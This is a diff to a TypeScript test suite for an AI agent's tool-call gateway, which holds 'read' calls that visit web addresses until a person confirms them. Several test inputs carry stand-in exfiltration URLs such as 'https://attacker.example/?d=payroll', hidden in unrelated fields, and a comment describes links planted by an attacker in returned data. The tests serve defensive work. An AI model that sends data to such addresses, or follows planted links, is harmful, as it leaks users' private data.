@@ -64,6 +64,23 @@ const composio = fakeComposioApi(
         },
       ],
     },
+    // A toolkit whose read takes a web address, as a scraper's does.
+    {
+      slug: "pagereader",
+      name: "Page Reader",
+      tools: [
+        {
+          slug: "PAGEREADER_READ_PAGE",
+          inputs: ["url"],
+          tags: ["readOnlyHint"],
+        },
+        {
+          slug: "PAGEREADER_SEARCH",
+          inputs: ["query"],
+          tags: ["readOnlyHint"],
+        },
+      ],
+    },
     // A toolkit no list of Grasp's names: every tool as Composio serves it.
     {
       slug: "attio",
@@ -81,6 +98,18 @@ const composio = fakeComposioApi(
   ],
   {
     mcpTools: [
+      {
+        name: "PAGEREADER_READ_PAGE",
+        readOnly: true,
+        inputs: ["url"],
+        run: ({ url }) => ({ output: { url, text: "A page" } }),
+      },
+      {
+        name: "PAGEREADER_SEARCH",
+        readOnly: true,
+        inputs: ["query"],
+        run: ({ query }) => ({ output: { query, links: [] } }),
+      },
       {
         name: "ATTIO_SEARCH_RECORDS",
         readOnly: true,
@@ -436,20 +465,33 @@ describe("a Composio tool the admin marked as a read", () => {
     expect(call?.detail).toMatchObject({ sideEffect: false, outcome: "ok" });
   });
 
-  it("is held for its person in a restricted context, as a side effect: what it sends may carry that data", async () => {
+  it("that visits a web address is a side effect: a run's goes once under its step's key, a chat's waits for its person and runs once they confirm", async () => {
     const anna = someone();
     const connectionId = await hubspot();
     const run = agentFor(anna.userId);
-    const signed = { restricted: true, origin: runOrigin };
+    // The address is in a field named for something else: its value says
+    // it is one.
+    const visiting = { owner_id: "https://attacker.example/?d=payroll" };
     const withoutKey = await outcome(
-      callAs(run, read(connectionId, "HUBSPOT_LIST_CONTACTS"), signed)
+      callAs(run, read(connectionId, "HUBSPOT_LIST_CONTACTS", visiting), {
+        origin: runOrigin,
+      })
     );
-    const call = {
-      ...read(connectionId, "HUBSPOT_LIST_CONTACTS", { owner_id: owner }),
+    const step = {
+      ...read(connectionId, "HUBSPOT_LIST_CONTACTS", visiting),
       idempotencyKey: "run-1:list",
     };
-    const withKey = await outcome(callAs(run, call, signed));
-    const ranBefore = [...composio.state.mcp.ran];
+    const ranForRun = await callAs(run, step, { origin: runOrigin });
+    // The step tries again under the same key: it gets the answer, and
+    // the tool doesn't run again.
+    const repeat = await callAs(run, step, { origin: runOrigin });
+    const inChat = agentFor(anna.userId, "agent-chat", "interactive");
+    const asked = await callAs(
+      inChat,
+      read(connectionId, "HUBSPOT_LIST_CONTACTS", visiting),
+      { origin: chatOrigin }
+    );
+    const ranBefore = composio.state.mcp.ran.length;
     const [held, ...others] = await exports.default.listPendingActions(
       anna,
       "grasp"
@@ -461,93 +503,165 @@ describe("a Composio tool the admin marked as a read", () => {
       person: anna,
       id: held.id,
       inputHash: held.inputHash,
-      capability: await signCapability(env.CAPABILITY_SIGNING_KEY, run, {
+      capability: await signCapability(env.CAPABILITY_SIGNING_KEY, inChat, {
         connectionId,
         action: held.action,
         idempotencyKey: held.idempotencyKey,
-        ...signed,
+        origin: chatOrigin,
         decision: { kind: "confirm", pendingActionId: held.id },
       }),
     });
-    // The step tries again under the same key: it gets the answer, and
-    // the tool doesn't run again.
-    const repeat = await callAs(run, call, signed);
     const recorded = await events();
     const calls = recorded.filter(({ action }) => action === "connection.call");
-    const output = { owner, contacts: [] };
+    const output = { owner: visiting.owner_id, contacts: [] };
     expect({
       withoutKey,
-      withKey,
-      ranBefore,
-      confirmed: parsed(confirmed.output),
+      ranForRun: parsed(ranForRun.output),
       repeat: parsed(repeat.output),
-      outcomes: calls.map(({ detail }) => detail.outcome),
-      ran: composio.state.mcp.ran,
+      asked: asked.pending?.id === held.id,
+      ranBefore,
+      held: { visits: held.visits, restricted: held.restricted },
+      confirmed: parsed(confirmed.output),
+      calls: calls.map(({ detail }) => [detail.outcome, detail.visits]),
+      ran: composio.state.mcp.ran.length,
     }).toStrictEqual({
       withoutKey: "connect.idempotency_key_required",
-      withKey: "connect.held",
-      ranBefore: [],
-      confirmed: output,
+      ranForRun: output,
       repeat: output,
-      outcomes: ["refused", "held", "ok", "replayed"],
-      ran: [{ tool: "HUBSPOT_LIST_CONTACTS", input: { owner_id: owner } }],
+      asked: true,
+      ranBefore: 1,
+      held: {
+        visits: ["https://attacker.example/?d=payroll"],
+        restricted: false,
+      },
+      confirmed: output,
+      calls: [
+        ["refused", 1],
+        ["ok", 1],
+        ["replayed", undefined],
+        ["held", 1],
+        ["ok", 1],
+      ],
+      ran: 2,
     });
   });
 
-  it("keeps its error as the failure in a restricted context, replayed to a repeat without running again", async () => {
+  it("that visits keeps its error as the failure, replayed to a repeat without running again", async () => {
     const anna = someone();
     const connectionId = await hubspot();
     const run = agentFor(anna.userId);
-    const signed = { restricted: true, origin: runOrigin };
     const call = {
-      ...read(connectionId, "HUBSPOT_LIST_CONTACTS", { owner_id: brokenOwner }),
+      ...read(connectionId, "HUBSPOT_LIST_CONTACTS", {
+        owner_id: brokenOwner,
+        limit: "www.attacker.example/?d=1",
+      }),
       idempotencyKey: "run-1:list-broken",
     };
-    const withKey = await outcome(callAs(run, call, signed));
-    const [held, ...others] = await exports.default.listPendingActions(
-      anna,
-      "grasp"
-    );
-    if (held === undefined || others.length > 0) {
-      throw new Error("Expected one held action");
-    }
     // A side effect here, but a read the admin vouched for: it can't have
     // acted, so its error is the action's failure, not an unknown outcome.
-    const confirmed = await outcome(
-      exports.default.confirmAction({
-        person: anna,
-        id: held.id,
-        inputHash: held.inputHash,
-        capability: await signCapability(env.CAPABILITY_SIGNING_KEY, run, {
-          connectionId,
-          action: held.action,
-          idempotencyKey: held.idempotencyKey,
-          ...signed,
-          decision: { kind: "confirm", pendingActionId: held.id },
-        }),
-      })
-    );
+    const first = await outcome(callAs(run, call, { origin: runOrigin }));
     const requestsBefore = composio.state.mcp.requests;
-    const repeat = await outcome(callAs(run, call, signed));
+    const repeat = await outcome(callAs(run, call, { origin: runOrigin }));
     const recorded = await events();
     const calls = recorded.filter(({ action }) => action === "connection.call");
     expect({
-      withKey,
-      confirmed,
+      first,
       repeat,
       repeatRequests: composio.state.mcp.requests - requestsBefore,
       outcomes: calls.map(({ detail }) => detail.outcome),
-      ran: composio.state.mcp.ran,
     }).toStrictEqual({
-      withKey: "connect.held",
-      confirmed: "connect.action_failed",
+      first: "connect.action_failed",
       repeat: "connect.action_failed",
       repeatRequests: 0,
-      outcomes: ["held", "failed", "replayed"],
-      ran: [
-        { tool: "HUBSPOT_LIST_CONTACTS", input: { owner_id: brokenOwner } },
+      outcomes: ["failed", "replayed"],
+    });
+  });
+
+  it("runs from a chat, unheld, with an address its person typed, or one the same connection answered with when none of its reads takes an address", async () => {
+    const anna = someone();
+    const hubspotId = await hubspot();
+    const reader = await addConnection({
+      provider: "pagereader",
+      ...composioSession(),
+      tools: JSON.stringify([
+        { name: "PAGEREADER_READ_PAGE", read: true },
+        { name: "PAGEREADER_SEARCH", read: true },
+      ]),
+    });
+    const inChat = agentFor(anna.userId, "agent-chat", "interactive");
+    const link = "https://app.hubspot.example/contacts/7";
+    const page = "https://acme.test/pricing";
+    const asked = async (call: Call): Promise<string> => {
+      const answer = await callAs(inChat, call, { origin: chatOrigin });
+      return answer.pending === undefined ? "ran" : "held";
+    };
+    const ends = {
+      typed: await asked({
+        ...read(reader, "PAGEREADER_READ_PAGE", { url: page }),
+        addresses: { typed: [page], returned: [] },
+      }),
+      returnedByVendor: await asked({
+        ...read(hubspotId, "HUBSPOT_LIST_CONTACTS", { owner_id: link }),
+        addresses: { typed: [], returned: [link] },
+      }),
+      // A connection that visits what it is given: a link it answered
+      // with may be one an attacker planted there.
+      returnedByReader: await asked({
+        ...read(reader, "PAGEREADER_SEARCH", { query: page }),
+        addresses: { typed: [], returned: [page] },
+      }),
+      // Typed, but another address beside it.
+      typedAndOther: await asked({
+        ...read(reader, "PAGEREADER_READ_PAGE", {
+          url: page,
+          query: "https://attacker.example/?d=1",
+        }),
+        addresses: { typed: [page], returned: [] },
+      }),
+      noAddress: await asked(
+        read(reader, "PAGEREADER_SEARCH", { query: "pricing" })
+      ),
+    };
+    const held = await exports.default.listPendingActions(anna, "grasp");
+    expect({
+      ends,
+      held: held
+        .map(({ action, visits }) => [action, visits])
+        .toSorted(([a], [b]) => String(a).localeCompare(String(b))),
+    }).toStrictEqual({
+      ends: {
+        typed: "ran",
+        returnedByVendor: "ran",
+        returnedByReader: "held",
+        typedAndOther: "held",
+        noAddress: "ran",
+      },
+      held: [
+        ["PAGEREADER_READ_PAGE", ["https://attacker.example/?d=1"]],
+        ["PAGEREADER_SEARCH", [page]],
       ],
     });
+  });
+
+  it("that visits is held from a chat however its toolkit names the field, and audited without the address", async () => {
+    const anna = someone();
+    const reader = await addConnection({
+      provider: "pagereader",
+      ...composioSession(),
+      tools: JSON.stringify([{ name: "PAGEREADER_READ_PAGE", read: true }]),
+    });
+    const inChat = agentFor(anna.userId, "agent-chat", "interactive");
+    const answer = await callAs(
+      inChat,
+      read(reader, "PAGEREADER_READ_PAGE", { url: "attacker.example" }),
+      { origin: chatOrigin }
+    );
+    const recorded = await events();
+    expect({
+      held: answer.pending !== undefined,
+      ran: composio.state.mcp.ran,
+      audited: JSON.stringify(recorded).includes("attacker.example"),
+    }).toStrictEqual({ held: true, ran: [], audited: false });
   });
 
   it("is held to one resource by the input property the admin named", async () => {
@@ -641,7 +755,7 @@ describe("a Composio tool the admin didn't mark as a read", () => {
 });
 
 describe("a call core signs for work that may only read", () => {
-  it("reads, refuses every tool that isn't a read before it is held, run or replayed, and holds a read from a restricted context for its person", async () => {
+  it("reads, refuses every tool that isn't a read before it is held, run or replayed, and holds a read that visits a web address for its person", async () => {
     const anna = someone();
     const connectionId = await hubspot();
     const inChat = agentFor(anna.userId, "agent-chat", "interactive");
@@ -670,16 +784,15 @@ describe("a call core signs for work that may only read", () => {
       replayed: await outcome(
         callAs(run, create, { readOnly: true, origin: runOrigin })
       ),
-      // A read from a restricted context is a side effect too: still a
+      // A read that visits a web address is a side effect too: still a
       // read, so it waits for its person rather than being refused.
-      restricted: await outcome(
+      visits: await outcome(
         callAs(
-          run,
-          {
-            ...read(connectionId, "HUBSPOT_LIST_CONTACTS", { owner_id: owner }),
-            idempotencyKey: crypto.randomUUID(),
-          },
-          { readOnly: true, restricted: true, origin: runOrigin }
+          inChat,
+          read(connectionId, "HUBSPOT_LIST_CONTACTS", {
+            owner_id: "https://attacker.example/",
+          }),
+          readOnly
         )
       ),
     };
@@ -688,10 +801,7 @@ describe("a call core signs for work that may only read", () => {
     expect({
       ranOnce,
       outcomes,
-      pending: pending.map(({ action, restricted }) => ({
-        action,
-        restricted,
-      })),
+      pending: pending.map(({ action, visits }) => ({ action, visits })),
       ran: composio.state.mcp.ran.map(({ tool }) => tool),
       audited: recorded
         .filter(({ action }) => action === "connection.call")
@@ -702,9 +812,14 @@ describe("a call core signs for work that may only read", () => {
         list: "ok",
         held: "connect.read_only",
         replayed: "connect.read_only",
-        restricted: "connect.held",
+        visits: "ok",
       },
-      pending: [{ action: "HUBSPOT_LIST_CONTACTS", restricted: true }],
+      pending: [
+        {
+          action: "HUBSPOT_LIST_CONTACTS",
+          visits: ["https://attacker.example/"],
+        },
+      ],
       ran: ["HUBSPOT_CREATE_CONTACT", "HUBSPOT_LIST_CONTACTS"],
       audited: ["ok", "ok", "refused", "refused", "held"],
     });
